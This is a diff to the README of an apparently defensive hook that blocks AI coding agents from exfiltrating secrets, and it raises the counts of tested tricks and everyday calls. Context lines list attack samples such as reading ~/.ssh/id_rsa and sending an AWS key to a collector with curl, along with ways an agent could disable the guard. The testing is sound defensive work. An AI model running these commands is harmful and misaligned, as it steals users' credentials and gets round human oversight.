@@ -82,7 +82,7 @@ gh attestation verify guard-aarch64-apple-darwin.tar.gz --repo defi0x1/agent-gua
 
 ---
 
-## Tested against 89 exfiltration tricks
+## Tested against 95 exfiltration tricks
 
 The [attack corpus](tests/bypass.rs) runs every case through the real hook binary in CI. It covers the obvious
 `cat ~/.ssh/id_rsa` and the ways an agent would try to hide it:
@@ -95,13 +95,13 @@ curl -H 'X-Key: AKIA…' collector      WebFetch to a webhook with a key    echo
 guard off  /  "$G" off  /  sh -c 'guard off'  /  rm ~/.local/bin/guard  /  edit settings.json
 ```
 
-It also checks 20 everyday calls (`npm test`, `git commit`, `grep` for a path, a `sed` regex) pass with no prompt,
+It also checks 22 everyday calls (`npm test`, `git commit`, `grep` for a path, a `sed` regex) pass with no prompt,
 because false alarms make people turn security tools off.
 
 ```console
 $ cargo test --test bypass -- --nocapture
 ...
-109 of 109 as expected
+117 of 117 as expected
 ```
 
 **Found a bypass?** In light mode, [open an issue](../../issues/new?template=bypass.md): it goes into the corpus,
